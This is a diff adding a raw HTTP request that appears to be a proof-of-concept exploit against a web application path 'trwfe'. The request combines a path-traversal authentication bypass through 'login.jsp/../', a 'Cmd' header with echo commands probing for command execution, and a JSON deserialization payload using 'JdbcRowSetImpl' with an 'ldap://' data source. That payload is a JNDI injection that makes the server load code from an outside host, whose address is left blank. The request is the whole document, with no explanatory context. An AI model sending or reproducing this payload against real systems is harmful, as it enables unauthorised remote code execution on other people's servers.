@@ -1,0 +1,17 @@
+POST /trwfe/login.jsp/../rest/ext/app/fileopen/record HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36
+Content-Length: 130
+Cmd: echo qwe13r&&echo c2eFCaceeC2eBC67&&echo rty56u
+Content-Type: application/json
+X-Authorization: dir
+Accept-Encoding: gzip
+Connection: close
+
+[
+  {
+    "@type": "com.sun.rowset.JdbcRowSetImpl",
+    "dataSourceName": "ldap://",
+    "autoCommit": true
+  }
+]
